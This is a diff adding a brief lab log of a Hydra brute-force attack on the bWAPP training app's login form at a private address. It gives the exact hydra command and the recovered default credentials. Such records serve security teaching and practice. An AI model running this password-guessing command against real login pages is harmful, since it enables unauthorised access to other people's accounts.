@@ -1,0 +1,11 @@
+Hydra Brute Force Attack Output
+-------------------------------
+
+Command Used:
+hydra -L users -P passwords 192.168.56.102 http-post-form "/bWAPP/login.php:login=^USER^&password=^PASS^&form=submit:Invalid credentials or user not activated"
+
+Hydra Result:
+[80][http-post-form] host: 192.168.56.102   login: bee   password: bug
+
+Status:
+Attack completed successfully. Valid credentials were identified.
